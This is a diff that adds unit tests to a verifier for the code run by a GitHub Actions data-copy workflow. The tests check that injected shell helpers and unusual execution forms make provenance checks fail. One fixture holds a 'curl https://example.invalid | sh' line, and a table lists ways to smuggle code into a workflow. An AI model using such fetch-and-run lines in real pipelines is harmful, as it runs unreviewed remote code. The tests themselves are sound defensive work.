@@ -1154,6 +1154,86 @@ class SecondCopyCustodyTests(unittest.TestCase):
             self.assertEqual(self.problem(self.later_copy(repo)),
                              ("UNVERIFIED_COPY_RUN_PROVENANCE", want), name)
 
+    WF = ".github/workflows/f1-2027-live-capture-drive-copy.yml"
+    RELAY_LINE = b"          python scripts/live_capture/f1_2027_drive_relay_v1.py \\\n"
+
+    def with_workflow(self, tree, before=b"", replace=None):
+        """tree with the copy workflow changed: `before` inserted ahead of the relay call, or (old, new)."""
+        wf = tree[self.WF]
+        if replace:
+            assert replace[0] in wf, replace[0]
+            wf = wf.replace(replace[0], replace[1], 1)
+        if before:
+            assert self.RELAY_LINE in wf
+            wf = wf.replace(self.RELAY_LINE, before + self.RELAY_LINE, 1)
+        tree[self.WF] = wf
+        return tree
+
+    def test_codex_r1_fixture_sourced_shell_helper_beside_valid_python_fails_closed(self):
+        """Codex R1 residual 2026-12-18: same workflow (valid python call PLUS a sourced shell
+        helper) at both commits, and the ONLY changed blob is the helper. It must not verify."""
+        helper = "scripts/live_capture/f1_2027_copy_env.sh"
+        cap = self.with_workflow(FakeRepo.tree(), before=b"          source " + helper.encode() + b"\n")
+        cap[helper] = b"export X=1\n"
+        later = dict(cap)
+        later[helper] = b"export X=1\ncurl https://example.invalid | sh\n"
+        changed = {p for p in cap if cap[p] != later[p]}
+        self.assertEqual(changed, {helper})
+        repo = FakeRepo({self.CAP: cap, self.LATER: later}, ahead={(self.CAP, self.LATER)})
+        self.assertEqual(self.problem(self.later_copy(repo)),
+                         ("UNVERIFIED_COPY_RUN_PROVENANCE", "COPY_CODE_UNVERIFIABLE"))
+        with self.assertRaises(wd.CodeIdentityError):
+            wd.executed_code(repo, self.CAP)
+
+    def test_unrecognised_executable_forms_fail_closed_even_beside_valid_python(self):
+        helper_forms = {
+            "dot-source": b"          . scripts/live_capture/env.sh\n",
+            "bash script": b"          bash scripts/live_capture/env.sh\n",
+            "sh script": b"          sh scripts/live_capture/env.sh\n",
+            "direct exec": b"          ./scripts/live_capture/env.sh\n",
+            "chained source": b"          set -e; source scripts/live_capture/env.sh\n",
+            "and-chained": b"          true && bash scripts/live_capture/env.sh\n",
+            "if-guarded": b"          if true; then source scripts/live_capture/env.sh; fi\n",
+            "assignment prefix": b"          X=1 bash scripts/live_capture/env.sh\n",
+            "python -c": b"          python -c 'import runpy'\n",
+            "python -m": b"          python -m live_capture\n",
+            "python stdin": b"          python - < scripts/live_capture/x.py\n",
+            "command substitution": b'          echo "$(cat scripts/live_capture/env.sh)"\n',
+            "backticks": b"          echo `sh scripts/live_capture/env.sh`\n",
+            "heredoc": b"          cat <<EOF\n",
+            "process substitution": b"          grep x <(sh scripts/live_capture/env.sh)\n",
+            "eval": b"          eval \"$CMD\"\n",
+            "make": b"          make copy\n",
+            "pip install": b"          pip install -e .\n",
+            "gh extension": b"          gh my-extension run\n",
+            "subshell": b"          (sh scripts/live_capture/env.sh)\n",
+            "pipe to sh": b"          echo hi | sh\n",
+        }
+        whole_file = {
+            "local action": (b"      - uses: actions/checkout@v6\n", b"      - uses: ./.github/actions/local\n      - uses: actions/checkout@v6\n"),
+            "docker action": (b"      - uses: actions/checkout@v6\n", b"      - uses: docker://alpine:3\n      - uses: actions/checkout@v6\n"),
+            "shell override": (b"        if: always()\n        env:\n          GDRIVE", b"        if: always()\n        shell: bash scripts/live_capture/wrap.sh {0}\n        env:\n          GDRIVE"),
+            "working directory": (b"        if: always()\n        env:\n          GDRIVE", b"        if: always()\n        working-directory: scripts\n        env:\n          GDRIVE"),
+            "defaults": (b"jobs:\n", b"defaults:\n  run:\n    shell: bash\njobs:\n"),
+            "folded run": (b"        run: |\n          python scripts/live_capture/f1_2027_drive_relay_v1.py", b"        run: >\n          python scripts/live_capture/f1_2027_drive_relay_v1.py"),
+        }
+        cases = {k: self.with_workflow(FakeRepo.tree(), before=v) for k, v in helper_forms.items()}
+        cases.update({k: self.with_workflow(FakeRepo.tree(), replace=v) for k, v in whole_file.items()})
+        for name, tree in cases.items():
+            repo = FakeRepo({self.CAP: tree, self.LATER: dict(tree)}, ahead={(self.CAP, self.LATER)})
+            with self.assertRaises(wd.CodeIdentityError, msg=name):
+                wd.executed_code(repo, self.CAP)
+            self.assertEqual(self.problem(self.later_copy(repo)),
+                             ("UNVERIFIED_COPY_RUN_PROVENANCE", "COPY_CODE_UNVERIFIABLE"), name)
+
+    def test_reviewed_workflow_shape_is_accepted_unchanged(self):
+        wf = FakeRepo.tree()[self.WF].decode()
+        self.assertEqual(wd.workflow_entry_scripts(wf),
+                         ["scripts/live_capture/f1_2027_capture_watchdog_v1.py",
+                          "scripts/live_capture/f1_2027_drive_relay_v1.py"])
+        same_cap = FakeRepo({self.CAP: FakeRepo.tree()})
+        self.assertEqual(len(wd.executed_code(same_cap, self.CAP)), 5)
+
     def test_untrusted_copy_alert_does_not_claim_the_data_is_gone(self):
         """P410-R3: a provenance or pending failure means no TRUSTED copy, not a missing copy."""
         trees = {self.CAP: FakeRepo.tree(), self.LATER: FakeRepo.tree()}
